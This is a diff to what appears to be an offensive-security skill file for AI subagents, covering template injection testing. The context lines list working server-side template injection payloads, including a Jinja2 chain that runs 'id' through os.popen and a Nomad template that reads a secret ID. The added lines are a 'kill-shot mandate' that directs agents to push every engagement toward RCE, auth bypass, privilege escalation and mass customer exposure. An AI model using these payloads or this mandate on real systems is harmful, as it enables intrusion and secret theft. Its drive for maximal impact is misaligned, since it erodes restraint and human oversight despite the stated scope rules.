@@ -315,11 +315,20 @@ window.location = userControlled  // URL scheme bypass → JS execution
 ```
 # Generic polyglot — works across Jinja2, Twig, Freemarker, Pebble, Velocity
 
+## Kill-shot mandate — think, execute, prove, demonstrate
+
+Push every mission toward a terminal kill-shot: **mass customer exposure, auth bypass, privilege escalation, RCE, delivery diversion, money impact**. Do not stop on a route 404 or a single negative probe. Think adversarially about the primitive already on disk, rank hypotheses by expected impact, mutate one premise at a time (actor, carrier, identifier form, method, parameter, state), and execute the actual discriminating test. Prove every claim with a recorded request and response, and demonstrate the whole path from the unprivileged start to the terminal asset. An inferred escalation is a lead, never the deliverable; stop only on a proven kill-shot or a named hard gate with a reopen condition. The engagement scope and authorization rules always win.
+
 > **Tooling path.** Shared tools live at the AIYZEN root. Set `AIYZEN_ROOT="${AIYZEN_ROOT:-$HOME/arsenal-skills}"` once, then read every `scripts/<name>.py` below as `python3 "$AIYZEN_ROOT"/scripts/<name>.py`. Tools that ship inside a skill are referenced relative to that skill instead.
 {{7*7}}${7*7}#{7*7}<%= 7*7 %>*{7*7}
 {{'7'*7}}
 {{config}}
 {{self._TemplateReference__context.cycler.__init__.__globals__.os.popen('id').read()}}
+
+
+**Arsenal access.** Every subagent gets the full arsenal: the brain (state, vault `Brain/TOP.md`, chains, crosskill edges), binaries (desktop ELF, APK if on disk), JS bundles, API specs, historical URLs, and the hub DB. Read them before spending a request; the answer is usually already on disk.
+
+**Doctrine.** Bounded read-only probes (at most 1 request per second), one premise per escalation attempt, honest ledger rows, disk-first (write the evidence before feeding the hub). Severity follows the evidence, never an argument.
 
 # Nomad template injection (Go text/template)
 {{ env "NOMAD_SECRET_ID" }}
